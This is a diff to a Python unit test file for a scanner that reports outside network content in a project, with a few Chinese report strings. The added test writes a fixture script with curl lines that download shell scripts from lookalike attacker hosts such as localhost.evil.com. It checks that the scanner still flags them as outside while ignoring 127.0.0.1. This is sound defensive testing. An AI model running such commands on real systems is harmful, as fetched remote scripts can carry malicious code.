@@ -43,6 +43,12 @@ class ExternalContentTest(unittest.TestCase):
         self.assertEqual([i["name"] for i in found["items"] if i["runs_directly"]], ["https://get.example.com/x"])
         self.assertNotIn("hunter2", json.dumps(found))
 
+    def test_this_computer_and_test_names_are_not_outside(self):
+        write(self.root, {"run.sh": "curl -o a http://127.0.0.1:80/a\ncurl -o b http://example.test/b.bin\n"
+                                    "curl -o c https://localhost.evil.com/c.sh\ncurl -o d http://127.0.0.1.evil.com/d.sh\n"})
+        names = [i["name"] for i in external.collect(self.root)["items"] if "run.sh:" in i["sources"][0]["where"]]
+        self.assertEqual(names, ["http://127.0.0.1.evil.com/d.sh", "https://localhost.evil.com/c.sh"])
+
     def test_what_the_sandbox_saw_sets_the_status(self):
         found = external.collect(self.root, {"dependencies": {"python": {"packages": [{"name": "PyYAML"}]}}}, [
             ("context-001", "ModuleNotFoundError: No module named 'cv2.data'\n"),
@@ -58,7 +64,7 @@ class ExternalContentTest(unittest.TestCase):
                         "--static-only", "--format", "json"], check=True, capture_output=True)
         lines, rows = tui.report_content(output, "kit")
         text = "\n".join(row["text"] for row in rows)
-        for expected in ("未檢查的外部內容", "Python 套件（4）", "Git repo（1）", "⚠ 下載後直接執行"):
+        for expected in ("未檢查的外部內容", "Python 套件（4）", "Git repo（1）", "下載後直接執行", "SkillGuard 都沒有下載"):
             self.assertIn(expected, text)
         self.assertLess(text.index("未檢查的外部內容"), text.index("③"))
         self.assertTrue(any("未檢查的外部內容：Python 套件 4、Node 套件 2" in line for line in lines), lines)
